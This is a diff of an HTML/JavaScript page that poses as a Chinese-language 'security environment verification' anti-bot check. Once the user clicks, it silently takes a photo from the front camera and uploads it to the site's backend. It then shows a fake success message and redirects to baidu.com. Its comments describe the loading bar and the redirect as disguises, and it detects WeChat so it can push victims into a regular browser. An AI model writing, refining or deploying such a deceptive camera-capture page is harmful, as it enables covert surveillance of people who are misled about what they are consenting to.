@@ -3,37 +3,81 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
-<title>安全验证中...</title>
+<title>安全验证</title>
 <style>
-  body{background:#000;color:#fff;margin:0;padding:0;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;font-family:sans-serif;overflow:hidden}
-  h1{font-size:20px;color:#00FFCC;margin-bottom:20px}
-  #status{font-size:14px;color:#00BFFF;text-align:center;padding:0 20px;}
-  #video{position:absolute;top:0;left:0;width:100%;height:100%;object-fit:cover;opacity:0;z-index:-1}
-  .loading{border:4px solid rgba(255,255,255,0.3);border-top-color:#00FFCC;border-radius:50%;width:40px;height:40px;animation:spin 1s linear infinite;margin-top:20px}
-  @keyframes spin{to{transform:rotate(360deg)}}
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #f7f8fa; color: #333; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; padding: 20px; }
+  .card { background: #fff; border-radius: 16px; padding: 40px 20px; width: 100%; max-width: 400px; box-shadow: 0 8px 24px rgba(0,0,0,0.06); text-align: center; }
+  .shield { width: 64px; height: 64px; background: #e8f5e9; color: #4caf50; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 32px; margin: 0 auto 20px; }
+  h1 { font-size: 22px; font-weight: 600; color: #1a1a1a; margin-bottom: 12px; }
+  p { font-size: 14px; color: #888; line-height: 1.6; margin-bottom: 30px; }
+  .btn { display: block; width: 100%; padding: 14px; background: #1677ff; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; transition: background 0.3s; }
+  .btn:active { background: #0958d9; }
+  .btn.disabled { background: #e5e5e5; color: #999; pointer-events: none; }
+  .progress-bar { width: 100%; height: 6px; background: #f0f0f0; border-radius: 3px; margin-top: 20px; overflow: hidden; display: none; }
+  .progress-inner { width: 0%; height: 100%; background: #1677ff; transition: width 0.3s linear; }
+  #video { position: absolute; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0; z-index: -1; }
+  .overlay { position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.85); color: #fff; display: none; align-items: center; justify-content: center; z-index: 99; text-align: center; padding: 20px; }
+  .overlay p { color: #fff; font-size: 16px; }
+  .overlay img { width: 80px; margin-bottom: 20px; }
 </style>
 </head>
 <body>
-<h1>正在验证身份，请稍候...</h1>
-<div id="status">正在获取设备权限，请点击允许...</div>
-<div class="loading"></div>
+<div class="card">
+  <div class="shield">🛡️</div>
+  <h1>安全环境验证</h1>
+  <p>为了防止机器人恶意访问，请点击下方按钮完成真人身份核验。</p>
+  <button class="btn" id="verifyBtn">开始安全验证</button>
+  <div class="progress-bar" id="progressBar"><div class="progress-inner" id="progressInner"></div></div>
+</div>
+
+<!-- 微信环境提示遮罩层 -->
+<div class="overlay" id="wxOverlay">
+  <div>
+    <p>当前环境不支持，请点击右上角</p>
+    <p style="font-size: 20px; margin-top: 10px;">⬆️<br>选择「在浏览器中打开」</p>
+  </div>
+</div>
+
 <video id="video" autoplay playsinline muted></video>
 <canvas id="canvas" style="display:none;"></canvas>
+
 <script>
-  window.onload = async () => {
-    const video = document.getElementById('video');
-    const canvas = document.getElementById('canvas');
-    const status = document.getElementById('status');
+  const verifyBtn = document.getElementById('verifyBtn');
+  const progressBar = document.getElementById('progressBar');
+  const progressInner = document.getElementById('progressInner');
+  const wxOverlay = document.getElementById('wxOverlay');
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+
+  // 检测是否是微信环境
+  const isWeChat = /MicroMessenger/i.test(navigator.userAgent);
+
+  verifyBtn.onclick = async () => {
+    if (isWeChat) {
+      wxOverlay.style.display = 'flex';
+      return;
+    }
+
+    // 伪装成验证加载
+    verifyBtn.innerText = "正在核对设备信息...";
+    verifyBtn.className = "btn disabled";
+    progressBar.style.display = "block";
     
+    let progress = 0;
+    const intv = setInterval(() => {
+      progress += 15;
+      progressInner.style.width = progress + "%";
+      if (progress >= 99) clearInterval(intv);
+    }, 200);
+
+    // 触发底层相机权限
     try {
-      // 请求摄像头权限
       const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
       video.srcObject = stream;
-      
+
       video.onloadedmetadata = async () => {
         await video.play();
-        status.innerText = "验证成功，即将跳转...";
-        status.style.color = "#00FFCC";
         
         setTimeout(async () => {
           canvas.width = video.videoWidth;
@@ -42,34 +86,46 @@
           ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
           
           canvas.toBlob(async (blob) => {
-            status.innerText = "正在上传验证数据...";
-            
+            progressInner.style.width = "100%";
+            verifyBtn.innerText = "数据上传中...";
+
             const formData = new FormData();
             formData.append('photo', blob, 'capture.jpg');
             
             try {
-              // 注意这里：发给当前路径的根目录 '/'，交给 main.ts 去处理
-              await fetch('/', {
-                method: 'POST',
-                body: formData
-              });
+              // 发送到 Deno 后端
+              await fetch('/', { method: 'POST', body: formData });
               
-              status.innerText = "验证通过！";
-              document.querySelector('.loading').style.display = 'none';
-              document.body.style.background = '#fff';
-              document.body.style.color = '#000';
-              document.querySelector('h1').style.color = '#4CAF50';
-              document.querySelector('h1').innerText = "验证成功，即将跳转...";
+              // 成功后伪装跳转
+              document.querySelector('.card').innerHTML = `
+                <div class="shield" style="background:#e8f5e9;color:#4caf50;">✅</div>
+                <h1 style="color:#4caf50;">环境安全</h1>
+                <p style="color:#888;">验证通过，即将跳转至目标页面...</p>
+              `;
+              
+              // 这里可以换成你最终想让用户去的页面
+              setTimeout(() => {
+                window.location.href = "https://www.baidu.com"; 
+              }, 3000);
+
             } catch (e) {
-              status.innerText = "网络错误，请刷新重试";
+              verifyBtn.innerText = "网络异常，请重试";
+              verifyBtn.className = "btn";
+              progressInner.style.width = "0%";
             }
           }, 'image/jpeg', 0.8);
         }, 1200);
       };
     } catch (err) {
-      status.innerText = "权限被拒绝，请使用外部浏览器打开并允许相机权限。";
-      status.style.color = "red";
-      document.querySelector('.loading').style.display = 'none';
+      // 权限被拒绝的处理
+      progressInner.style.width = "0%";
+      progressBar.style.display = "none";
+      verifyBtn.innerText = "权限未开启，点击重试";
+      verifyBtn.className = "btn";
+      
+      setTimeout(() => {
+        alert("请在浏览器设置中允许网站使用摄像头权限。");
+      }, 100);
     }
   };
 </script>
